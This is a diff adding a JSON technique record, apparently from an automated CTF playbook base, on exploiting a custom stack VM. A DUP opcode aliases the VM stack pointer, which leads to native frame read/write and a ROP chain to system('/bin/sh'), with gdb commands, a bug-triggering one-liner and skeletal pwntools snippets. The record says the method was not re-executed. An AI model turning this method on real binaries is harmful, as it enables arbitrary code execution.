@@ -1,0 +1,366 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "LattiaVM",
+    "VM stack pointer corruption",
+    "DUP aliasing"
+  ],
+  "related_techniques": [
+    "vm-opcode-corruption",
+    "rop-chain"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "VM struct layout and opcode dispatcher",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "sp corruption trace at the stack boundary",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Native frame read/write and control-flow proof",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "sp controlled through DUP",
+      "Native return address leaked/overwritten",
+      "Shell or flag"
+    ],
+    "artifacts": [
+      "VM program",
+      "gdb trace",
+      "ROP chain"
+    ],
+    "confidence": "medium"
+  },
+  "failure_modes": [
+    {
+      "symptom": "sp write crashes immediately",
+      "likely_cause": "Wrong boundary index or struct padding",
+      "alternative": "Map offsets in gdb and adjust for the value width",
+      "next_technique": "vm-opcode-corruption"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 45,
+    "max_minutes": 120,
+    "notes": "Depends on how much of the VM must be reversed."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-stack-vm-sp-corruption",
+  "technique_id": "TECH-40642468965F19FB",
+  "name": "Stack-VM exploitation — DUP aliases the stack pointer",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "vm_exploitation",
+  "platform": "Custom stack-based VM in a native binary",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "C",
+    "VM",
+    "ROP",
+    "x86-64"
+  ],
+  "description": "The VM keeps int32_t stack[N] and int32_t sp in the native frame. push has no bound check, and DUP is implemented as pop(); push(x); push(x). At sp == N the second push writes the sp field itself, giving the attacker control of the VM stack pointer; subsequent pushes/pops read and write the native frame, including saved rbp and the return address.",
+  "concept": "A VM opcode that aliases its own stack pointer converts a VM-level value into native memory access, enabling leakless ROP without a separate memory-corruption bug.",
+  "objective": "Use VM opcodes to overwrite the native return address and redirect execution.",
+  "prerequisites": [],
+  "indicators": [
+    "Custom VM with PUSH/POP/DUP/SWAP/HALT",
+    "VM state object on the native stack",
+    "Missing sp bound check",
+    "DUP implemented as pop/push/push"
+  ],
+  "flag_method": {
+    "method": "ROP to system('/bin/sh') or ret2win and read the flag.",
+    "location": "Spawned shell or win function output.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "VM state on the native stack turns VM bugs into native memory corruption.",
+    "DUP at sp == capacity writes the sp field itself.",
+    "Leakless ROP is possible when the VM can read the frame it will return through."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from 2026 CTF write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and mechanics extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T10:27:20.220961+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from 2026 CTF write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and mechanics extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "stack-based VM",
+      "DUP/SWAP opcodes",
+      "unbounded push",
+      "VM struct in main frame"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "layout",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map the VM state in the native frame",
+      "action": "Reverse the dispatcher and locate stack[], sp, and the surrounding saved registers.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "checksec --file=./vm; gdb -q ./vm -ex 'b main' -ex run -ex 'info frame'",
+      "commands": [
+        {
+          "shell": "checksec --file=./vm; gdb -q ./vm -ex 'b main' -ex run -ex 'info frame'",
+          "description": "",
+          "expected": "VM struct offsets and the saved rbp/return location relative to stack[]."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "VM struct offsets and the saved rbp/return location relative to stack[].",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Ghidra to recover the struct and opcode switch.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bug",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Confirm the sp alias",
+      "action": "Set sp to N via pushes, then execute DUP and watch the sp field change.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -c \"print('PUSH 1\\n'*256 + 'DUP')\" | ./vm",
+      "commands": [
+        {
+          "shell": "python3 -c \"print('PUSH 1\\n'*256 + 'DUP')\" | ./vm",
+          "description": "",
+          "expected": "sp is overwritten by the duplicated value."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "sp is overwritten by the duplicated value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check SWAP/ROLL for the same aliasing at the boundary.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "rw",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read and write the native frame",
+      "action": "Set sp to the index of the saved return, pop to leak it, then push the ROP chain.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "# after DUP sets sp, push/pop address native slots\n# index = (saved_ret - stack_base) // 4\npayload = vm_push(sp_index) + vm_pop()  # leak\npayload += vm_push(sp_index) + vm_push(gadget)  # overwrite",
+      "language": "python",
+      "tool": "",
+      "expected": "Saved return leaked and overwritten.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If canary sits between, leak it first with a pop and preserve it.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "rop",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Build the chain and trigger",
+      "action": "Write a ret2win or ret2libc chain, then HALT so the VM epilogue returns.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "rop = p64(pop_rdi) + p64(binsh) + p64(system)\n# write rop words through VM pushes at the saved-return index\nio.sendline(vm_program)",
+      "language": "python",
+      "tool": "",
+      "expected": "Shell or flag output.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a stack pivot if the VM program size is limited.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "layout",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map the VM state in the native frame",
+      "action": "Reverse the dispatcher and locate stack[], sp, and the surrounding saved registers.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "checksec --file=./vm; gdb -q ./vm -ex 'b main' -ex run -ex 'info frame'",
+      "commands": [
+        {
+          "shell": "checksec --file=./vm; gdb -q ./vm -ex 'b main' -ex run -ex 'info frame'",
+          "description": "",
+          "expected": "VM struct offsets and the saved rbp/return location relative to stack[]."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "VM struct offsets and the saved rbp/return location relative to stack[].",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Ghidra to recover the struct and opcode switch.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bug",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Confirm the sp alias",
+      "action": "Set sp to N via pushes, then execute DUP and watch the sp field change.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -c \"print('PUSH 1\\n'*256 + 'DUP')\" | ./vm",
+      "commands": [
+        {
+          "shell": "python3 -c \"print('PUSH 1\\n'*256 + 'DUP')\" | ./vm",
+          "description": "",
+          "expected": "sp is overwritten by the duplicated value."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "sp is overwritten by the duplicated value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check SWAP/ROLL for the same aliasing at the boundary.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "rw",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read and write the native frame",
+      "action": "Set sp to the index of the saved return, pop to leak it, then push the ROP chain.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "# after DUP sets sp, push/pop address native slots\n# index = (saved_ret - stack_base) // 4\npayload = vm_push(sp_index) + vm_pop()  # leak\npayload += vm_push(sp_index) + vm_push(gadget)  # overwrite",
+      "language": "python",
+      "tool": "",
+      "expected": "Saved return leaked and overwritten.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If canary sits between, leak it first with a pop and preserve it.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "rop",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Build the chain and trigger",
+      "action": "Write a ret2win or ret2libc chain, then HALT so the VM epilogue returns.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "rop = p64(pop_rdi) + p64(binsh) + p64(system)\n# write rop words through VM pushes at the saved-return index\nio.sendline(vm_program)",
+      "language": "python",
+      "tool": "",
+      "expected": "Shell or flag output.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a stack pivot if the VM program size is limited.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "checksec",
+    "gdb",
+    "pwntools",
+    "ghidra"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T10:27:20.221513+00:00",
+  "updated_at": "2026-12-02T10:27:20.221526+00:00"
+}
